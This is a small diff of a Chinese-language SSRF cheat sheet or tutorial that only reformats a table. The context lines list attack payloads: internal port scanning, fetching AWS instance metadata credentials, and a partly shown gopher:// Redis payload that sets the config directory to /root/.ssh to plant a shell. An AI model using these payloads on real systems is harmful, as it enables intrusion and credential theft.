@@ -80,7 +80,7 @@ gopher://127.0.0.1:6379/_CONFIG%20SET%20dir%20%2Froot%2F.ssh%0D%0A_CONFIG%20SET%
 ## 攻击链汇总
 
 | 目标 | Payload | 说明 |
-| ------|---------|------|
+| ------ | --------- | ------ |
 | 内网探测 | `?url=http://192.168.x.x:port` | 端口扫描 |
 | AWS元数据 | `?url=http://169.254.169.254/latest/meta-data/` | 获取凭证 |
 | Redis写Shell | `gopher://127.0.0.1:6379/...` | 写入WebShell |
